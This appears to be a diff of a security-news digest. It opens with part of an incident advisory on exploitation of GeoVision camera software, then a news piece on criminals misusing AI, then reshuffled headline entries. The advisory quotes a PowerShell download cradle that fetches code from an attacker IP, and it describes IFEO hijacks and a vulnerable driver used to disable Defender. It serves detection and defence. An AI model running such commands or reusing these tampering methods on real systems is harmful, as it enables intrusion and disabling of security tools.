-We observed a.ps1 being detonated in memory before searching for writable directories and checking if Microsoft Defender is active on the victim's environment. The secondary script (b.ps1) was written to disk before being detonated using WMI. This script also performed the same writable folder probe as the previous script before downloading kvckiller.sys. Closer inspection via VirusTotal reveals this to be a Windows kernel-mode driver (wsftprm.sys) that's previously been abused in Bring Your Own Vulnerable Driver (BYOVD) attacks as a way for threat actors to tamper with antivirus protections like Microsoft Defender.
-
-Figure 3: VirusTotal search for wsftprm.sys, which has been seen in the wild as kvckiller.sys
-
-At this stage of the attack, we also observed attackers configuring three IFEO Debugger hijacks, which abuse a Windows troubleshooting feature. Image File Execution Options (IFEO) lets administrators configure a "debugger" to start when a particular executable is launched. The setting is stored in the Windows Registry under a key named for that executable.
-
-This particular attack targeted Windows Defender components MsMpEng.exe (the Microsoft Defender Antivirus engine), SecurityHealthService.exe (the Windows Security service), and SecurityHealthSystray.exe (the Windows Security notification-area app).
-
-When Windows or another component tries to start one of those executables, the IFEO setting redirected the launch to systray.exe instead. This is a likely attempt to interfere with the launch of those components, as redirecting the launch to systray.exe can keep the intended security process from starting, depending on how the replacement is configured.
-
-Finally, c.ps1 was detonated in memory. This script's main purpose was to download and execute update.exe in the current directory, which was a custom Golang loader (reaching out to 156.246.94[.]183). At the time of the investigation, this IP was associated with the domain cctv-update[.]top, which was registered on November 7 at 02:40 UTC. This binary includes a BitTorrent Mainline DHT client and a PKARR resolver (Public-Key Addressable Resource Records). Together, they let it use a public key to find the server's current addresses on the DHT, allowing the operator to move infrastructure without registering a domain or losing access to it.
-
-On some endpoints, we also saw update.exe set up a scheduled task (PackageUpdater), which was configured to execute C:\WINDOWS\system32\config\systemprofile\update.exe every 15 minutes, which restarts update.exe if it stops. On some endpoints, we also saw the scheduled task PackageUpdater_Startup running at system startup with SYSTEM privileges.
-
-Finally, we observed this loader downloading XMRig (ApplyUpdate.exe), the open-source cryptominer that's been popular with threat actors in various attacks.
-
-Mitigation guidance
-
-This attack is a reminder that internet-exposed software can give attackers a foothold inside an organization. Organizations should remove unnecessary public access to GeoVision devices and management interfaces, placing them behind a VPN or restricting access to trusted IP addresses.
-
-Organizations running GeoVision should also look for signs of compromise, including unexpected command shells or PowerShell launched by GeoStartupAgentService.exe, and review the indicators listed in this advisory. If malicious activity is found, defenders should isolate impacted hosts and preserve evidence before removing files or changing configurations.
-
-Additionally, based on our static analysis of update.exe, we have identified several more detection opportunities for organizations:
-
-DNS queries to 8.8.8[.]8, 8.8.4[.]4, or 1.1.1[.]1 initiated by a process other than the system DNS client
-
-Outbound UDP DHT traffic on port 6881 or similar from a GeoVision server/process WebCamServer.exe
-
-schtasks /Create commands launched by update.exe
-
-Finally, the Huntress SOC has seen several previous incidents involving attackers targeting camera systems in order to carry out malicious activity. Organizations should treat camera management applications and software as part of the enterprise attack surface.
-
-Indicators of Compromise (IOCs)
-
-Item
-
-Description
-
-ApplyUpdate.exe
-
-XMRig miner
-
-PowerShell Files: a, b, c
-
-SHA256:
-
-b673c4d707828abedc767a2be6badef7454492e62c37e30cf3cc5a402fd3647b
-
-PowerShell scripts observed in the attacks
-
-wsftprm.sys
-
-Kvckiller.sys
-
-SHA256:
-
-ff5dbdcf6d7ae5d97b6f3ef412df0b977ba4a844c45b30ca78c0eeb2653d69a8
-
-Vulnerable driver abused in incident
-
-2.59.133[.]151
-
-WebCamServer.exe observed reaching out to this IP. Likely source of exploitation
-
-45.32.117[.]34
-
-IP that PowerShell scripts (a, b, and c ) were launched from
-
-156.246.94[.]183
-
-IP address that the custom Golang loader (update.exe) was reaching out to
-
-cctv-update[.]top
-
-The IP 156.246.94[.]183 resolved to this domain
-
-update.exe
-
-SHA256: f1235751c9e48e5732b7b183dc2bb175a19e4c6401dfd0e96b4cfdd0d8c54b4c
-
-Golang binary
-
-PackageUpdater
-
-PackageUpdater_Startup
-
-Scheduled tasks
-
-MITRE ATT&CK
-
-Tactic
-
-Technique
-
-Context
-
-Resource Development
-
-Stage Capabilities: Upload Malware (T1608.001)
-
-The threat actor hosted the PowerShell scripts a, b, and c on 45.32.117[.]34, and exploited endpoints retrieved and launched them from that server.
-
-Initial Access
-
-Exploit Public-Facing Application (T1190)
-
-The threat actor exploited publicly exposed GeoVision webcam software across nine accounts and 13 organizations. All malicious activity stemmed from GeoStartupAgentService.exe on endpoints whose external IPs Shodan tied to publicly exposed GeoVision devices or management interfaces.
-
-Execution
-
-Scheduled Task/Job: Scheduled Task (T1053.005)
-
-The PackageUpdater scheduled task executed C:\WINDOWS\system32\config\systemprofile\update.exe, the threat actor's Golang loader, every 15 minutes.
-
-Execution
-
-Command and Scripting Interpreter: PowerShell (T1059.001)
-
-The threat actor ran a PowerShell download cradle, powershell -c iex (new-object net.webclient).downloadstring('hxxp://45.32.117[.]34/a'), which launched the later scripts b and c.
-
-Execution
-
-Command and Scripting Interpreter: Windows Command Shell (T1059.003)
-
-The exploited GeoStartupAgentService.exe process spawned a command shell, on many endpoints under the NT AUTHORITY\SYSTEM account, to launch PowerShell.
-
-Persistence
-
-Scheduled Task/Job: Scheduled Task (T1053.005)
-
-On some endpoints, the threat actor's malware created the scheduled task PackageUpdater, which ran update.exe every 15 minutes, and PackageUpdater_Startup, which ran at system startup with SYSTEM privileges. Both tasks were designed to create persistence.
-
-Defense Impairment
-
-Modify Registry (T1112)
-
-The threat actor wrote three IFEO Debugger settings to the Windows Registry, under keys named for the Microsoft Defender and Windows Security executables, to redirect their launch to systray.exe.
-
-Defense Impairment
-
-Disable or Modify Tools (T1685)
-
-The threat actor's PowerShell scripts attempted to disable Microsoft Defender. They also configured IFEO Debugger hijacks that redirected launches of MsMpEng.exe, SecurityHealthService.exe and SecurityHealthSystray.exe to systray.exe, likely to keep those security components from starting.
-
-Discovery
-
-File and Directory Discovery (T1083)
-
-The threat actor's scripts a and b each searched the endpoint for writable directories before taking further action.
-
-Discovery
-
-Software Discovery: Security Software Discovery (T1518.001)
-
-The threat actor's script a checked whether Microsoft Defender was active in the victim's environment.
-
-Command and Control
-
-Ingress Tool Transfer (T1105)
-
-The threat actor's script b downloaded kvckiller.sys, a Windows kernel-mode driver that VirusTotal identifies as wsftprm.sys, and c downloaded the custom Golang loader update.exe. The loader then downloaded the XMRig cryptominer as ApplyUpdate.exe.
-
-Command and Control
-
-Dynamic Resolution (T1568)
-
-The threat actor's update.exe loader, which reached out to 156.246.94[.]183, included a BitTorrent Mainline DHT client and a PKARR resolver. Together they used a public key to find the server's current addresses on the DHT, which let the operator move infrastructure without registering a domain.
-
-Impact
-
-Resource Hijacking: Compute Hijacking (T1496.001)
-
-The threat actor deployed the XMRig cryptominer (ApplyUpdate.exe) on exploited endpoints to hijack their compute resources for cryptocurrency mining.
-
-### [Hackers' Overreliance on AI Can Result in Weaker Cyber-Attacks, Proofpoint Researcher Says](https://www.infosecurity-magazine.com/news/hackers-ai-weaker-cyber-attacks/)
-2026-11-13 · Infosecurity Magazine · Proofpoint
-
-> Even in vulnerability exploitation, where AI has been found to discover and exploit flaws rapidly, AI-generated exploits often have significant weaknesses over human-based activity
-
-For the past few years, cybercriminals have been adopting AI tools to enhance their malicious campaigns. However, one threat researcher has claimed that AI has not made any significant changes to the cyber threat landscape, and in many cases has made attacks less effective.
-
-Based on her findings and analysis of recent campaigns where AI was used by cybercriminals, Selena Larson, principal threat researcher at Proofpoint, shared during the IRISSCON 2026 conference in Dublin, Ireland, on November 11 how AI has, in many, cases has made attacks less effective.
-
-“We’ve all been told since 2023 that AI will make attackers better, faster and stronger. That they’ll have access to the same tools and resources as the best developers, security professionals and vulnerability researchers in the world, and will automatically become better at hacking. This is marketing nonsense, the data just doesn’t back up this assertion,” she noted.
-
-AI “Slop” Enters the Attack Chain
-
-While AI has enabled threat actors to increase the speed and scalability of campaigns, a number of groups have become overly reliant on these tools, leading to frequent errors – something Larson described as “AI slop.”
-
-Proofpoint has found such errors in AI generated malware. “We frequently run into malware where the code doesn’t actually work, there’s comments which want to do one thing, but the malware is doing something completely different,” Larson said.
-
-A similar scenario has occurred with phishing campaigns observed by Proofpoint over the past year. Larson highlighted the case of a threat actor tracked as TA4903, which specializes in business email compromise (BEC) and phishing campaigns.
-
-Historically, the group has impersonated US government entities to target organizations across a range of sectors, using sophisticated lures.
-
-However, Larson said that since the group started adopting AI tools in their attack chains, their lures have really gone downhill.
-
-This is because the AI generated emails often do not match up with the subjects and attachment – sometimes leaving the body of the message blank.
-
-In addition to AI-generated lures, the group now primarily creates phishing websites using AI coding tools. These vibe coded sites are often simplistic and take on a similar appearance in terms of colors and formatting, making them easier for targets to detect.
-
-Larson also pointed out that the use of AI-generated phishing messages to ensure correct region-specific grammar and spelling, can even make lures less believable.
-
-“Human beings often don’t know how to spell, they often are bad at grammar, people aren’t trying to be overly polished. So, I think that’s actually a bit of a detriment to some of these actors,” she added.
-
-Even in vulnerability exploitation, where AI has been found to discover and exploit flaws rapidly, AI-generated exploits often have significant weaknesses over human-based activity.
-
-Larson cited the example of the ‘BlueMoon’ exploit chain first observed in August 2026, which involved three Microsoft Chrome browser vulnerabilities chained together.
-
-The threat actors used large language models (LLMs) to write exploits, using information given in patch release notes. However, the AI-generated exploit itself was highly flawed, often not behaving as intended and generating significant noise, making attempts easily identifiable for defenders.
-
-No Change in Cyber Defense Priorities
-
-Larson said it is important to emphasize that AI is a productivity tool and does not automatically increase the sophistication of threat actor campaigns.
-
-“AI is only as good as its operator and this is, and it can lead to more sloppy mistakes,” she noted.
-
-As a result, cyber defense remains fundamentally the same. The biggest shift is the fact that AI is making it faster and easier for attackers to exploit vulnerabilities that cybersecurity professionals have been aware of for a long time.
-
-“Attacks are attacks and AI generally doesn’t really matter. Whatever you’re defending against, defense is going to remain the same,” Larson concluded.
-
 ### [Supply chain resilience in a semiconductor-powered world](https://www.mckinsey.com/industries/semiconductors/our-insights/supply-chain-resilience-in-a-semiconductor-powered-world)
 n/d · McKinsey Insights · McKinsey
 
@@ -92602,7 +91087,7 @@ Amid rising risks of obsolescence and geopolitical disruptions, manufacturers th
 n/d · McKinsey Insights · McKinsey
 
 
-## Business & Industry News (64)
+## Business & Industry News (63)
 ### [AI Adoption Contributes to Cybersecurity Job Cuts, ISC2 Finds](https://www.infosecurity-magazine.com/news/ai-cybersecurity-job-cuts-isc2/)
 2026-12-11 · Infosecurity Magazine
 
@@ -92664,11 +91149,11 @@ Less than half (47%) said they have questioned whether the data behind AI output
 
 Commenting on the findings, Scott Beale, CEO at ISC2, said: “Organizations of every kind are still trying to figure out the best ways to adopt, deploy, govern and secure AI. Cybersecurity professionals sit at a unique spot of knowing both the potential and risk this technology offers.”
 
-### [NCC Group appoints Serena Lang as Chair Designate](https://news.google.com/rss/articles/CBMiygFBVV95cUxNLUlBeGE4S0ZySVVnY0NVYzRDUnozSW8waGF5SzQ2R1h4R0ZEdFlIRlRyYUR2T0o2aVNyMnV4Wnd2NklmRGNEemRqYklES1NFZXpWUEpIV2R3X1lJVTFyQWQwcHlPWWx3NndFaThGdldiZXdpWkFhQWxxTmJ3aUlkR2xBUWUxd3hoaUl0Ni1jSFk1YUZVRi0xRWlGN0JjdV8xbXgtMW5fRmZGNFB6V01DMWRqdkhfclJpMi04U3lOUVZWSmVQTU9kcV9n?oc=5)
-2026-12-11 · Google News: NCC Group · NCC Group
-
 ### [Optiv's Former Consulting Arm Rebrands as Vobis ARC After June Acquisition](https://news.google.com/rss/articles/CBMigwFBVV95cUxNQW56emJMLUZnQ1ZYZ2JuVVI0X0NoUW83UVI2Z1VMVjNVR21Pb0g5OGhkb0VJVWdvS3d4WFZXMTVsX05TRXlRZU9vbE84NFE5aEpTaDdoLWxMdkdna0I4RXJKelJ0N0pRX1R6WHBYMmdaaGJGdVFkQjdYdXEzTTlFLVpPZw?oc=5)
 2026-12-10 · Google News: Optiv · Optiv
+
+### [KPMG’s Global Revenue Increases 4.3% as Audit Business Lags (1)](https://news.google.com/rss/articles/CBMitgFBVV95cUxQUW5PUDVLN0RrVVpYRG1kRnlIWmpRMGJoQVBxSndqNmFEWXBfM1p0b190WjF0LVh5UXVNbW1WSUNvU3lsR2RQb3g1QzltdVJTV2RMT3ZvMzB4S2xoVFhHaWgxaGZzTldCOW5hVFYxSHdGMUU1MWJLQ3cyZTU1SE1BUnVPUkRWWlNsb1hrMWJ0SVhCOXB2cUlBTkJuc2FJMUtCbTNYRVVuLTBiQmtaS2doNkJ3dEhNZw?oc=5)
+2026-12-10 · Google News: PwC · KPMG
 
 ### [Optiv consulting unit rebrands as Vobis ARC following acquisition](https://news.google.com/rss/articles/CBMingFBVV95cUxNbkhrUkFVQUVzakRGaTE0SWdweUtLSlczZEhtTUZYMFZXM3o5aEd2UkhJTk9mX0pQcGNUcndHSkJzbzctWXNxUnVHT1o5cHB1SVVIQUpRMEZIWXQ1eGRWUVZMWndtdk1tYzR6VG9aWWpKekRZbVAxb0h4aHRjZGotR3lsZ0NqYzBtU1VWQjgwcTlMNDBaLUVnODFES25LZw?oc=5)
 2026-12-10 · Google News: Optiv · Optiv
@@ -92682,7 +91167,7 @@ Commenting on the findings, Scott Beale, CEO at ISC2, said: “Organizations of 
 ### [NCC Group sees cybersecurity revenue growth and cyber EBITDA boost in FY26](https://news.google.com/rss/articles/CBMilAFBVV95cUxQWHNVQXlsbk1DWkMwRWZjSnNUeVk1bnR6cThIMGhjQ1VSMVAzTXFTeGZRZjkzOXNKRXd3d1Y0SVZGcllBUzN3UnZETnBUS3JIVTZiWXRnZ2tQUEU0VzJMVUtBdlQzSTNaUVdveDg1TEFoNVd2T0V5MzZVV1BuSzE1dDBsZmlNV2ZablZFTndjWFZyVUxY?oc=5)
 2026-12-10 · Google News: NCC Group · NCC Group
 
-### [Earnings call transcript: NCC Group posts FY 2026 turnaround as shares sink 18.8%](https://news.google.com/rss/articles/CBMizwFBVV95cUxNM0xuQzY0b0hLTDhvNkNPblNCQTFyRlNTS2ZVV0NEVEc5U3dWM1hiVmZGUEhaWTIzVjZOaVRhQzJBclpjUllsaklkM1JvZHdtQ082RlRWTEluMk1ScTJvLUNrSktKUTNVdjNtc3pJdGNaaXlnWTB4b1hVTzBYNzlJSk9KYjJYLVFMZ0tfRnFYczBGR1NxbnN3UHRtRG90MzByMlVvZzRTWk5BZ2VPaEVrUTNWaVNMZFZWVzYxNWdYS2doM1U3djhvb25WTjdHQTg?oc=5)
+### [Earnings call transcript: NCC Group posts FY 2026 turnaround as shares sink 18.8%](https://news.google.com/rss/articles/CBMi1gFBVV95cUxNMllTM0dvV3hGR2h6U0JWektKWGlhRTVhM0FhMVd0RGQ4X01oREczZzdqS0VpbEp0Y1A4YVFwRzBVVFdoejdwWWVBU2RZRmcyX3VqZ09EWDdxQXBFRExoa3E0SllPbF9XUGJxaDk2NEV2MWJoTF85dUxRZnNTZ3hlLWFHMlpKVkxUM3ZqdUFueXpjNUdjRUVVbm9xVFBYcU5QSy13Vy1zWDFYVGsySGIxMWg3NmtwWEcxTDZ6NVA3bU1UdkotOEV6RHVsN0twb1pZREZfcmx3?oc=5)
 2026-12-10 · Google News: NCC Group · NCC Group
 
 ### [NCC Group plc 2026 Q4 - Results - Earnings Call Presentation (OTCMKTS:NCCGF) 2026-12-10](https://news.google.com/rss/articles/CBMingFBVV95cUxQYkN5SWxLa0hKV0FVSXJBNnduRzZydUgxRGdiWTlHYm5jbXVoak90b3hhR2xwWU9SMFhwLURJbnNISGFmM3FPWEQyM1V2M0tOWExTNkhTeDFTM2RueE5adDZReVpJR0t2d3pGR3k2dl9yNjU4ZXlEZlNUSnNlTjM3U3FocU03S1kxSGRjME91U0laRlU4SzEtSWtiMWlUUQ?oc=5)
@@ -96036,6 +94521,13 @@ This extra layer of protection verifies agent identities against Google’s Agen
 
 Image credits: Julia Perova / Vladimka production / Shutterstock.com
 
+### [CrowdStrike to Participate in Upcoming Investor Conferences](https://ir.crowdstrike.com/news-releases/news-release-details/crowdstrike-participate-upcoming-investor-conferences-8)
+2026-11-25 · CrowdStrike IR News · CrowdStrike
+
+> (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date:...
+
+AUSTIN, Texas --(BUSINESS WIRE)--Nov. 25, 2026-- CrowdStrike Holdings, Inc. (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date: Wednesday, December 2, 2026 Presentation Time:
+
 ### [From vision to reality: agentic AI at Cisco Live Melbourne](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m11/from-vision-to-reality-agentic-ai-at-cisco-live-melbourne.html?source=rss)
 2026-11-25 · Cisco Newsroom · Cisco Security
 
@@ -96084,13 +94576,6 @@ What excites me most over the next 12 months is that engineers are going to have
 Think about the traditional engineering lifecycle. I started my career as a TAC engineer, so I know this firsthand. We spent hours manually configuring equipment, troubleshooting issues, and working through complex problems. Sometimes we'd make a configuration mistake, and when a customer's network was down, we'd be waiting hours for them to email us the logs so we could even start troubleshooting. Researching complex interoperability across multi-vendor environments, digging through thousands of log lines, and validating compliance architectures could take days or even weeks of manual effort. I've lived that reality, and that's what makes the change we're seeing today so significant.
 
 Over the next 12 months, as Agentic Operations move from sandbox pilots into live production, engineers will spend far less time on that manual effort. Autonomous agents will handle telemetry aggregation, diagnostics, and baseline verification in seconds, freeing engineers to focus on what really matters: solving complex problems, applying engineering judgment and delivering better outcomes for customers.
-
-### [CrowdStrike to Participate in Upcoming Investor Conferences](https://ir.crowdstrike.com/news-releases/news-release-details/crowdstrike-participate-upcoming-investor-conferences-8)
-2026-11-25 · CrowdStrike IR News · CrowdStrike
-
-> (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date:...
-
-AUSTIN, Texas --(BUSINESS WIRE)--Nov. 25, 2026-- CrowdStrike Holdings, Inc. (NASDAQ: CRWD) today announced that it is scheduled to present at the following investor conferences: UBS Global Technology and AI Conference Location: Scottsdale, AZ Date: Wednesday, December 2, 2026 Presentation Time:
 
 ### [Global Private Equity Operating Partner and Value Creation Study](https://news.google.com/rss/articles/CBMiVkFVX3lxTE9nc3JjY3g2MUhLaGRURXhJUktCcTQ1MHh4amhheFgzMmxzNHBXSE81UllZSUc3WGxQYTF5WkJwWl9CX3ZuOWxZdFBHY1U2aFpqVzkybW9B?oc=5)
 2026-11-25 · Google News: EY · Microsoft Security
@@ -96242,9 +94727,6 @@ As with my previous research into VirtualBox’s process hardening on Windows I 
 
 Unfortunately the behavior made me assume that it wouldn’t meet MSRC’s security servicing criteria and so the vulnerability wasn’t initially reported. While the criteria are useful, in cases like this where the expected behavior is unclear it can mean a real issue might not get reported. I’d like to thank the .NET team for getting a fix out so quickly.
 
-### [The promises and challenges of space-based data centers.](https://news.google.com/rss/articles/CBMibEFVX3lxTE1sUzJoUVlzN042WUJwRW5IYmFscGhjeENpUl9sN2NJX1gtdmNQOFlfYUtZaUVFVVlORlVaLWZ3SFVtOGM4Zjhhc21RV3FpeXFLWmYyRmMzVEVINmg5U01JRk55S21HNTRwTTRuVw?oc=5)
-2026-11-22 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
 ### [Palo Alto Networks to Present at Upcoming Investor Event](https://investors.paloaltonetworks.com/news-releases/news-release-details/palo-alto-networks-present-upcoming-investor-event-14)
 2026-11-20 · Palo Alto IR News · Palo Alto Networks
 
@@ -96275,9 +94757,6 @@ Today’s announcement does not constitute an offer to sell or the solicitation 
 > Fortinet’s fourth straight leader recognition highlights its work to strengthen industrial resilience, simplify IT/OT security, and support secure AI adoption SUNNYVALE, Calif
 
 Fortinet’s fourth straight leader recognition highlights its work to strengthen industrial resilience, simplify IT/OT security, and support secure AI adoption SUNNYVALE, Calif., Nov. 19, 2026 (GLOBE NEWSWIRE) -- Fortinet® (NASDAQ: FTNT), the global cybersecurity leader driving the convergence of IT
-
-### [PWC Revenue](https://news.google.com/rss/articles/CBMiTEFVX3lxTFBHMlNGV0RHUlhGTU1hek9pTU9MS0RYdWhBZUJHcGZ0RDdZbmV1VW4yZ1dEUDVBcVBvZFFxRVMwcGpuZTlaY3FmdDJFd2c?oc=5)
-2026-11-19 · Google News: PwC · PwC
 
 ### [Palo Alto Networks to Acquire Applied Compute, Bringing Secure Open-Weight AI to the Enterprise](https://investors.paloaltonetworks.com/news-releases/news-release-details/palo-alto-networks-acquire-applied-compute-bringing-secure-open)
 2026-11-18 · Palo Alto IR News · Palo Alto Networks
@@ -96312,6 +94791,9 @@ The shares are expected to begin trading on the Nasdaq Global Select Market on N
 A registration statement relating to these securities was declared effective by the Securities and Exchange Commission on November 18, 2026. The offering is being made only by means of a prospectus. Copies of the final prospectus may be obtained, when available, from: Goldman Sachs & Co. LLC, Attention: Prospectus Department, 200 West Street, New York, NY 10282, by telephone at (866) 471-2526, or by email at prospectus-ny@ny.email.gs.com; or Morgan Stanley & Co. LLC, Attention: Prospectus Department, 180 Varick Street, 2nd Floor, New York, NY 10014, or by email at prospectus@morganstanley.com.
 
 Today’s announcement does not constitute an offer to sell or the solicitation of an offer to buy these securities, nor shall there be any sale of these securities in any state or jurisdiction in which such offer, solicitation, or sale would be unlawful prior to registration or qualification under the securities laws of any such state or jurisdiction.
+
+### [What Research Solutions (RSSS) Said on Its Q1 Earnings Call](https://news.google.com/rss/articles/CBMiugFBVV95cUxPcThGLUxhT2k5VEF5dlZ1NmxsenhtWHBPV2VUVjVoaHFQZ2J2YWtwWEd1UC0zRmZ6eFU1ZjBtTUxXOUJYTWxJT1RrRmlVbl9OVk9sVjZEcl80TFhhNGYtODFGNi1DVnFBSVZKVEtBaW9wYkxJZVk4eEhLdThOc2tnbjRjMTlfSjVvN2hLUHdaakZvRlJZOTQxTjBMcENXU0VxaWU1R0pCYThmaDZCd0VsTFUyelZrZHlXcEE?oc=5)
+2026-11-17 · Google News: NCC Group · NCC Group
 
 ### [LVMH’s Media Division announces strategic partnership with OpenAI](https://openai.com/index/lvmh-media-division-partnership)
 2026-11-16 · OpenAI Blog
@@ -96374,7 +94856,7 @@ Like what you heard? Be sure to subscribe to our free Signals and Space Briefing
 T-Minus: Space-Cyber Briefing is a production of N2K CyberWire. ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠N2K⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠ is your nexus for discovery and connection for people, technology, and ideas shaping the future of secure innovation. Learn how at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
 
 
-## Policy, Legal & Compliance (71)
+## Policy, Legal & Compliance (72)
 ### [Court of Appeals for the Ninth Circuit Lowers the Article III Hurdle for Certain Data-Breach Plaintiffs, but Defenses Remain](https://databreaches.net/2026/12/12/court-of-appeals-for-the-ninth-circuit-lowers-the-article-iii-hurdle-for-certain-data-breach-plaintiffs-but-defenses-remain/)
 2026-12-12 · Databreaches.net
 
@@ -101051,6 +99533,9 @@ Huntress has partnered with DEFCERT to chart an upgrade path to 800-171 Revision
 
 Learn more about how Huntress helps you achieve and maintain CMMC compliance.
 
+### [Trump taps Pentagon CIO to replace Cairncross as top WH cyber official](https://news.google.com/rss/articles/CBMiswFBVV95cUxPY2hIMGRDNkpQdmJycmpFTVF3X2NZa0ljSlJVMW9NXy1hTkRXbTVlcENrenlKSldzRVJrbm52VU13Nkp4MnhoUm02aDdlUmtZU0FUaU9XX2hHMDZCVjVPVVZabURLcUxxQzNDWG5SUDRuVGZZRDJUX1pKbFJYVS1pWHZDNWJQbVNLbVhiZGk5OENLMjdXV0pVbjhndXV6ejBwZk5Kak9JSHlUaG1QeXFOMXBJYw?oc=5)
+2026-11-20 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
 ### [From posture to root cause: Investigate OpenShift compliance with Elastic Agent Builder](https://www.elastic.co/security-labs/blog/openshift-compliance-elastic-agent-builder)
 2026-11-19 · Elastic Security Labs · Elastic Security
 
@@ -104572,6 +103057,9 @@ Attackers are already moving at machine speed inside the cloud control plane. Wi
 
 Wiz Cloud Remediation is generally available today across all major clouds. Check out the documentation (login required) to get started, or request a demo.
 
+### [3M Expands Collaboration With AWS To Scale Enterprise AI](https://news.google.com/rss/articles/CBMihwFBVV95cUxPQUViNlE4YmdGSDQ2OExqOEhSWVF4Y3NFSmsxUmttVl9oQzV6cGJMQm9fTnc5S1k1Z2pBQzlnTVVGZXREcGJGMFlxMm5HUjhmcXdZbGRGbXI0UzVCdDctVjB3Z1FMNnBjSnVzeUlzdUtjRkp5X0NPV1V1THNhNGdESFZKSHZzYzA?oc=5)
+2026-12-04 · Google News: NCC Group · NCC Group
+
 ### [AWS Announces New Continuum Capabilities to Boost AI Security](https://www.darkreading.com/cloud-security/aws-ai-agent-security-features-re-invent)
 2026-12-03 · Dark Reading
 
@@ -106204,11 +104692,11 @@ AgentSense is available as part of Cato AI Security for Users and Local Agents. 
 
 The post Introducing Cato AgentSense: Stop Unsafe Agent Actions Before They Execute appeared first on Cato Networks.
 
-### [SonicWall introduces AI-driven firewall assessment tool](https://news.google.com/rss/articles/CBMikAFBVV95cUxPYkFyRlFnR2pnUVc4UXFMOXNyeWZfYlZnaGpVeFR4YTY0YllveHFMM0p5R3NOZHJtS2hSeU9qZ1Z5ejNidTJjRjFwY0tVTVgyQ1RtY3RZbExVWmptaEV2a0xZN1B5c0o5eXhvRXFVeE94UzN1LWhTOWx6ZDUzU1lyV0s3MDVQODhRaG9ka2VvSWM?oc=5)
-2026-11-17 · Google News: SonicWall · SonicWall
-
 ### [Introducing ChatGPT for Sales](https://openai.com/index/introducing-chatgpt-for-sales)
 2026-11-17 · OpenAI Blog
+
+### [SonicWall introduces AI-driven firewall assessment tool](https://news.google.com/rss/articles/CBMikAFBVV95cUxPYkFyRlFnR2pnUVc4UXFMOXNyeWZfYlZnaGpVeFR4YTY0YllveHFMM0p5R3NOZHJtS2hSeU9qZ1Z5ejNidTJjRjFwY0tVTVgyQ1RtY3RZbExVWmptaEV2a0xZN1B5c0o5eXhvRXFVeE94UzN1LWhTOWx6ZDUzU1lyV0s3MDVQODhRaG9ka2VvSWM?oc=5)
+2026-11-17 · Google News: SonicWall · SonicWall
 
 ### [Introducing OpenAI for Chile](https://openai.com/index/introducing-openai-for-chile)
 2026-11-17 · OpenAI Blog
@@ -106386,19 +104874,155 @@ Ep 111
 
 Dave Bittner is joined by guests ⁠Lauren Zabierek⁠ and ⁠Bob Lord⁠, co-founders of the ⁠Software Safety Institute⁠. Lauren and Bob discuss the launch of the Software Safety Institute, the work behind its creation, and the push for greater accountability among software manufacturers. Join Dave, Lauren and Bob to learn why insecure software creates preventable harm and why the answer requires more than asking users to patch faster. Drawing on automotive safety, their work on CISA’s Secure by Design initiative, market incentives, public education, and regulation, they describe how SSI hopes to make software safety visible and measurable.
 
-### [Introducing ChatGPT Wallet](https://openai.com/index/introducing-chatgpt-wallet)
-2026-11-13 · OpenAI Blog
 
-
-## Pricing & Licensing (2)
-### [10 XDR Platforms Compared on Pricing & Value (2027)](https://news.google.com/rss/articles/CBMiigFBVV95cUxPVGVPZmpFMGNnMGVmZHRPVlRRRUp2WlJVQW53UGM3eUN3QlkwNFRtbDlqc1dUa3QxRGRmLTg1Q1BjMEo5cXFUX3hoMDRzNlhXdlllMmpHcDRudGFJMmxHOFhOZUo4cGR2ci1jdWR5YTB2RmQ3ZGVXbXpyZFpUN3BpbHpBVS1KWHVLS2fSAYoBQVVfeXFMT1RlT2ZqRTBjZzBlZmR0T1ZUUUVKdlpSVUFud1BjN3lDd0JZMDRUbWw5anNXVGt0MURkZi04NUNQYzBKOXFxVF94aDA0czZYV3ZZZTJqR3A0bnRhSTJsRzhYTmVKOHBkdnItY3VkeWEwdkZkN2RlV216cmRaVDdwaWx6QVUtSlh1S0tn?oc=5)
-2026-12-09 · Google News: Trellix · Trellix
-
+## Pricing & Licensing (1)
 ### [EDR Pricing Comparison: Top 10 EDR Solutions Compared (2027)](https://news.google.com/rss/articles/CBMiWkFVX3lxTFA2YlNmZkVjcURQUExaSFQ4em5SRVpvWURyVFBoSFRyUkdTTVRDWUVpQ0lMcFhnamRaZTAzUVA0VHpKdC1Md0lkdDU3YkF1aFFxYlN1MDlQRmVEQdIBWkFVX3lxTFA2YlNmZkVjcURQUExaSFQ4em5SRVpvWURyVFBoSFRyUkdTTVRDWUVpQ0lMcFhnamRaZTAzUVA0VHpKdC1Md0lkdDU3YkF1aFFxYlN1MDlQRmVEQQ?oc=5)
 2026-12-03 · Google News: Trellix · Trellix
 
 
-## General Security News (620)
+## General Security News (616)
+### [Cloudflare to stop its 1.1.1.1 DNS service in Belgium on January 2](https://www.bleepingcomputer.com/news/security/cloudflare-to-stop-its-1111-dns-service-in-belgium-on-january-2/)
+2026-12-13 · Bleeping Computer · Cloudflare
+
+> The internet giant launched its free public DNS resolver in 2018 to provide fast, secure, privacy-focused DNS resolution
+
+Cloudflare will withdraw its 1.1.1.1 public DNS resolver from Belgium on January 2, 2027, following a court order requiring it to block access to copyright-infringing websites.
+
+The internet giant launched its free public DNS resolver in 2018 to provide fast, secure, privacy-focused DNS resolution. It translates domain names into IP addresses to establish connections between user devices and site-hosting servers.
+
+Typically, DNS-based blocking requires resolvers to stop resolving targeted domains, but users can circumvent these restrictions by switching to resolvers that do not enforce the blocks.
+
+At the request of rights holders DAZN and The 12th Player, the Commercial Court of Brussels ordered Cloudflare to block access to copyright-infringing websites and imposed a penalty of up to €100,000 per day for noncompliance.
+
